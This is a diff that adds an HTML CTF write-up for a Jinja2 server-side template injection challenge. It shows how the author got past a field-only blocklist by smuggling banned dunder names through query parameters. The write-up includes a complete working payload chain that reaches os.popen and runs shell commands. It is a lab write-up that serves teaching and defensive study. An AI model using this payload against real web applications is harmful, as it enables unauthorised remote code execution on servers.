@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>SSTI with filter bypass using the query parameters</title>
+<link rel="stylesheet" href="../../assets/style.css">
+<link rel="stylesheet" href="../../assets/highlight.css">
+</head>
+<body>
+<div class="sidebar-backdrop" onclick="document.body.classList.remove('menu-open')"></div>
+<div class="app">
+  <nav class="sidebar">
+    <h2>🚩 CTFS</h2>
+    <a class="nav-item" href="../../index.html"><span class="nav-emoji">🏠</span><span>Home</span></a>
+    <a class="nav-item" href="../../ctfs/index.html"><span class="nav-emoji">🚩</span><span>CTFS</span></a>
+    <a class="nav-item" href="../../ctfs/nitectf.html"><span class="nav-emoji">🧪</span><span>niteCTF</span></a>
+    <a class="nav-item active" href="../../ctfs/bsidectf/index.html"><span class="nav-emoji">🚩</span><span>BsideCtf</span></a>
+  </nav>
+  <div class="main">
+    <div class="topbar">
+      <button onclick="document.body.classList.add('menu-open')" aria-label="Open menu">☰</button>
+      <span class="tb-title">SSTI with filter bypass using the query parameters</span>
+    </div>
+    <div class="content">
+<h1 style="font-size:1.3rem;">📄 SSTI with filter bypass using the query parameters</h1>
+<p class="challenge">CTF Writeup: Messmer's Flame — SSTI via Query Parameter Smuggling</p>
+
+<div class="part" style="border-left-color:var(--a)">
+<h2>Summary</h2>
+<p>This challenge is a website where you "speak a decree" to a character named Messmer, and whatever you type gets echoed back. The app runs your text through a template engine (Jinja2) before sending it back. That's dangerous, because if you can sneak special syntax into your text, the engine doesn't just print it.</p>
+<p>The app tried to stop this with a blocklist — it checks your input for dangerous words and characters like <code>.</code>, <code>_</code>, <code>'</code>, <code>config</code>, and <code>flag</code>, and refuses anything containing them. But the blocklist only checked one input field (<code>decree</code>). It never checked the URL's query string, even though a comment in the page's JavaScript hinted that query parameters get used too. That gap let us smuggle every "banned" word in through the URL instead, fully bypassing the filter, then pull those words into the template using safe, filter-approved Jinja tricks.</p>
+</div>
+
+<div class="part" style="border-left-color:var(--b)">
+<h2>Exploitation Steps</h2>
+
+<div class="step">
+<h3>1. Check if your input just gets echoed, or actually gets executed.</h3>
+<pre class="code"><span class="tok-v">POST</span> <span class="tok-op">/</span><span class="tok-v">lands</span><span class="tok-op">-</span><span class="tok-v">between</span><span class="tok-op">/</span><span class="tok-v">api</span><span class="tok-op">/</span><span class="tok-v">messmer</span><span class="tok-op">/</span><span class="tok-v">decree</span>
+<span class="tok-op">{</span><span class="tok-s">&quot;decree&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;hello&quot;</span><span class="tok-op">}</span></pre>
+<p>Response: <code>{"flame":"hello", ...}</code>. On its own this looks like plain reflection — totally normal. The real test is sending something that only means something to a template engine, not to a human. We tried math expressions a template engine would evaluate but a plain string would just print as-is:</p>
+<pre class="code"><span class="tok-op">{</span><span class="tok-op">{</span><span class="tok-n">7</span><span class="tok-op">*</span><span class="tok-n">7</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">,</span> $<span class="tok-op">{</span><span class="tok-n">7</span><span class="tok-op">*</span><span class="tok-n">7</span><span class="tok-op">}</span><span class="tok-op">,</span> <span class="tok-c">#{7*7}</span></pre>
+</div>
+
+<div class="step">
+<h3>2. Get blocked, and use the error message as your first real clue.</h3>
+<p>Sending <code>{{</code>, <code>.</code>, or the word <code>flag</code> all triggered the same refusal:</p>
+<pre class="code"><span class="tok-op">{</span><span class="tok-s">&quot;message&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;The flame recoils; that word is blasphemy, and the ward holds.&quot;</span><span class="tok-op">,</span><span class="tok-s">&quot;warded&quot;</span><span class="tok-op">:</span><span class="tok-v">true</span><span class="tok-op">}</span></pre>
+<p>That tells you there's a blocklist scanning your raw text before anything else happens.</p>
+</div>
+
+<div class="step">
+<h3>3. Poke at the blocklist until it breaks, instead of around it.</h3>
+<p>We tried <code>{%7b</code> (a <code>{</code> followed by the URL-encoded version of a second <code>{</code>). The blocklist missed it, because it only matches the literal string <code>{{</code> — but the server still choked on it:</p>
+<pre class="code"><span class="tok-op">{</span><span class="tok-s">&quot;error&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;TemplateSyntaxError&quot;</span><span class="tok-op">,</span><span class="tok-s">&quot;message&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;The flame sputters on thy words.&quot;</span><span class="tok-op">,</span><span class="tok-s">&quot;speaker&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;Messmer&quot;</span><span class="tok-op">}</span></pre>
+<p>This is huge. A <code>TemplateSyntaxError</code> can only come from an actual template engine trying (and failing) to parse your text. That confirms: SSTI is real, and the blocklist is just a dumb text filter sitting in front of it.</p>
+</div>
+
+<div class="step">
+<h3>4. Use the specific error wording to fingerprint the engine, and find what the filter doesn't catch.</h3>
+<p><code>TemplateSyntaxError</code> and the general style of the error is a Jinja2 signature. Jinja has two kinds of tags: <code>{{ }}</code> (print something) and <code>{% %}</code> (run a statement, like an if-block). The blocklist only blocked the literal string <code>{{</code> — it never blocked <code>{%</code>. So we switched to statement tags entirely:</p>
+<pre class="code"><span class="tok-op">{</span><span class="tok-s">&quot;decree&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;{% if 7*8==56 %}yes{% else %}no{% endif %}&quot;</span><span class="tok-op">}</span></pre>
+<p>the reply was <code>yes</code>. This passed clean and let us confirm code was really executing, all without ever typing the blocked <code>{{</code>.</p>
+</div>
+
+<div class="step">
+<h3>5. Map out exactly what's blocked by testing one thing at a time.</h3>
+<p>Through trial and error, sending one suspicious character or word per request, we built a mental blocklist: <code>. _ ] ' config flag</code> all triggered the "blasphemy" message. Anything built only from letters, <code>{% %}</code>, parentheses, and pipes (<code>|</code>) sailed through.</p>
+</div>
+
+<div class="step">
+<h3>6. Go back to the page source for a way around the filter entirely.</h3>
+<p>The front-end JavaScript revealed the request actually forwards the URL's query string along with your decree:</p>
+<pre class="code"><span class="tok-f">fetch</span><span class="tok-op">(</span><span class="tok-s">&#x27;/lands-between/api/messmer/decree&#x27;</span> <span class="tok-op">+</span> <span class="tok-v">location</span><span class="tok-op">.</span><span class="tok-v">search</span><span class="tok-op">,</span> <span class="tok-op">{</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">}</span><span class="tok-op">)</span></pre>
+<p>The comment above it even said the "full rite" needs words "smuggled through the query string." We tested whether the blocklist also scans query parameters — it doesn't. Words like <code>__class__</code> or <code>flag</code> sitting in the URL never triggered a block. That's the entire exploit in one sentence: the filter guards <code>decree</code>, but the server also reads from the URL, and nobody told the filter to guard that too.</p>
+</div>
+
+<div class="step">
+<h3>7. Reach the live request object from inside decree.</h3>
+<p>Flask automatically makes a variable called <code>request</code> available inside every template. We confirmed it was reachable:</p>
+<pre class="code"><span class="tok-op">{</span><span class="tok-s">&quot;decree&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;{% if request is defined %}REQOK{% endif %}&quot;</span><span class="tok-op">}</span></pre>
+<p>Response: <code>REQOK</code>.</p>
+</div>
+
+<div class="step">
+<h3>8. Learn the "transform" trick: turn request.args into something with no dot.</h3>
+<p>Normally in Jinja you'd write <code>request.args</code> to get the dictionary of query parameters. But <code>.</code> is blocked. Jinja has a filter called <code>attr()</code> that does the exact same job as a dot, just by passing the attribute's name as a piece of data instead of typing it after a dot:</p>
+<pre class="code"><span class="tok-v">request</span><span class="tok-op">.</span><span class="tok-v">args</span>              <span class="tok-c">{# blocked: contains a dot #}</span>
+<span class="tok-v">request</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-s">&#x27;args&#x27;</span><span class="tok-op">)</span>      <span class="tok-c">{# same effect, but &#x27;args&#x27; is quoted — and quotes are blocked too #}</span></pre>
+<p>So we needed a way to produce the plain word <code>args</code> without ever typing a quote mark. Jinja's <code>dict()</code> function builds a dictionary from keyword arguments, and keyword arguments don't need quotes:</p>
+<pre class="code"><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">args</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span>          <span class="tok-c">{# builds {&#x27;args&#x27;: 1} — the word &quot;args&quot; appears with no quotes #}</span>
+<span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">args</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span>      <span class="tok-c">{# turns it into just the keys: [&#x27;args&#x27;] #}</span>
+<span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">args</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span>  <span class="tok-c">{# grabs the first item: the plain string &quot;args&quot; #}</span></pre>
+<p>Put together:</p>
+<pre class="code"><span class="tok-v">request</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">args</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span></pre>
+<p>is a completely dot-free, quote-free way of writing <code>request.args</code>. We tested it live:</p>
+<pre class="code"><span class="tok-v">POST</span> <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span>?<span class="tok-v">x</span><span class="tok-op">=</span><span class="tok-v">hello</span>
+<span class="tok-op">{</span><span class="tok-s">&quot;decree&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;{% print(request|attr(dict(args=1)|list|first)) %}&quot;</span><span class="tok-op">}</span></pre>
+<p>Response:</p>
+<pre class="code"><span class="tok-f">ImmutableMultiDict</span><span class="tok-op">(</span><span class="tok-op">[</span><span class="tok-op">(</span><span class="tok-s">&#x27;x&#x27;</span><span class="tok-op">,</span> <span class="tok-s">&#x27;hello&#x27;</span><span class="tok-op">)</span><span class="tok-op">]</span><span class="tok-op">)</span></pre>
+<p>— proof it worked.</p>
+</div>
+
+<div class="step">
+<h3>9. Use the same trick to turn any query value into an attribute name — this is how __class__ gets "typed" without typing it.</h3>
+<p>Once we could read <code>request.args</code>, we could call <code>.get()</code> on it (again via <code>attr()</code>, no dots) to pull out values from the URL — and crucially, those values are just plain text to us, we can feed them straight into another <code>attr()</code> call as the next attribute name:</p>
+<pre class="code"><span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">args</span><span class="tok-op">=</span><span class="tok-v">request</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">args</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>   <span class="tok-c">{# request.args #}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">get</span><span class="tok-op">=</span><span class="tok-v">args</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">get</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>        <span class="tok-c">{# request.args.get #}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n1</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">x</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>                 <span class="tok-c">{# request.args.get(&#x27;x&#x27;) → whatever is in ?x=... #}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">h1</span><span class="tok-op">=</span><span class="tok-v">request</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-v">n1</span><span class="tok-op">)</span> <span class="tok-k">%}</span>                          <span class="tok-c">{# if ?x=__class__, this is the same as request.__class__ #}</span></pre>
+<p>So if the URL has <code>?x=__class__</code>, then <code>n1</code> becomes the string <code>"__class__"</code> — and that string was never typed in <code>decree</code>, it only exists in the URL, where the filter never looks. Then <code>request|attr(n1)</code> uses that string as the attribute name, which is exactly the same as writing <code>request.__class__</code> by hand. This one pattern — pull a word from the URL, then feed it into <code>attr()</code> — is what let us keep going deeper (<code>__mro__</code>, <code>__subclasses__</code>, <code>_wrap_close</code>, <code>__init__</code>, <code>__globals__</code>, <code>popen</code>, <code>read</code>) without ever typing a single banned word inside <code>decree</code> itself.</p>
+</div>
+
+<div class="step">
+<h3>10. Chain enough of these hops to reach os.popen and run a command.</h3>
+<pre class="code">?<span class="tok-v">x</span><span class="tok-op">=</span><span class="tok-v">__class__</span><span class="tok-op">&amp;</span><span class="tok-v">y</span><span class="tok-op">=</span><span class="tok-v">__mro__</span><span class="tok-op">&amp;</span><span class="tok-v">z</span><span class="tok-op">=</span><span class="tok-v">__subclasses__</span><span class="tok-op">&amp;</span><span class="tok-v">a</span><span class="tok-op">=</span><span class="tok-v">__name__</span><span class="tok-op">&amp;</span><span class="tok-v">b</span><span class="tok-op">=</span><span class="tok-v">_wrap_close</span><span class="tok-op">&amp;</span><span class="tok-v">c</span><span class="tok-op">=</span><span class="tok-v">__init__</span><span class="tok-op">&amp;</span><span class="tok-v">e</span><span class="tok-op">=</span><span class="tok-v">__globals__</span><span class="tok-op">&amp;</span><span class="tok-v">g</span><span class="tok-op">=</span><span class="tok-v">popen</span><span class="tok-op">&amp;</span><span class="tok-v">h</span><span class="tok-op">=</span><span class="tok-v">read</span><span class="tok-op">&amp;</span><span class="tok-v">i</span><span class="tok-op">=</span><span class="tok-v">id</span></pre>
+<pre class="code"><span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">args</span><span class="tok-op">=</span><span class="tok-v">request</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">args</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">get</span><span class="tok-op">=</span><span class="tok-v">args</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">get</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n1</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">x</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n2</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">y</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n3</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">z</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n5</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">a</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n6</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">b</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n7</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">c</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n8</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">e</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n10</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">g</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n11</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">h</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">n12</span><span class="tok-op">=</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">i</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">h1</span><span class="tok-op">=</span><span class="tok-v">request</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-v">n1</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">h2</span><span class="tok-op">=</span><span class="tok-op">(</span><span class="tok-v">h1</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-v">n2</span><span class="tok-op">)</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">last</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">subs</span><span class="tok-op">=</span><span class="tok-op">(</span><span class="tok-v">h2</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-v">n3</span><span class="tok-op">)</span><span class="tok-op">)</span><span class="tok-op">(</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">eq</span><span class="tok-op">=</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">equalto</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">matches</span><span class="tok-op">=</span><span class="tok-v">subs</span><span class="tok-k">|</span><span class="tok-f">selectattr</span><span class="tok-op">(</span><span class="tok-v">n5</span><span class="tok-op">,</span><span class="tok-v">eq</span><span class="tok-op">,</span><span class="tok-v">n6</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">target</span><span class="tok-op">=</span><span class="tok-v">matches</span><span class="tok-k">|</span><span class="tok-v">first</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">ginit</span><span class="tok-op">=</span><span class="tok-v">target</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-v">n7</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">gglob</span><span class="tok-op">=</span><span class="tok-v">ginit</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-v">n8</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">dget</span><span class="tok-op">=</span><span class="tok-v">gglob</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">get</span><span class="tok-op">=</span><span class="tok-n">1</span><span class="tok-op">)</span><span class="tok-k">|</span><span class="tok-v">list</span><span class="tok-k">|</span><span class="tok-v">first</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">po</span><span class="tok-op">=</span><span class="tok-f">dget</span><span class="tok-op">(</span><span class="tok-v">n10</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">out</span><span class="tok-op">=</span><span class="tok-f">po</span><span class="tok-op">(</span><span class="tok-v">n12</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">redname</span><span class="tok-op">=</span><span class="tok-v">n11</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-k">set</span> <span class="tok-v">result</span><span class="tok-op">=</span><span class="tok-v">out</span><span class="tok-k">|</span><span class="tok-f">attr</span><span class="tok-op">(</span><span class="tok-v">redname</span><span class="tok-op">)</span> <span class="tok-k">%}</span>
+<span class="tok-k">{%</span> <span class="tok-f">print</span><span class="tok-op">(</span><span class="tok-f">result</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">)</span> <span class="tok-k">%}</span></pre>
+<p>Written out in plain English: get request's class → walk up its family tree (<code>__mro__</code>) to Python's base <code>object</code> class → list every class currently loaded (<code>__subclasses__()</code>) → find the one called <code>_wrap_close</code> (a small helper class that happens to live inside the <code>os</code> module) → reach its <code>__init__.__globals__</code>, which is really just <code>os</code>'s own internal dictionary of everything it defines → grab <code>popen</code> out of that dictionary → call it with a shell command → read the output. Swap the command (<code>i=id</code>) for whatever you need, like <code>i=cat flag.txt</code>, to get the flag.</p>
+</div>
+</div>
+    </div>
+  </div>
+</div>
+</body>
+</html>
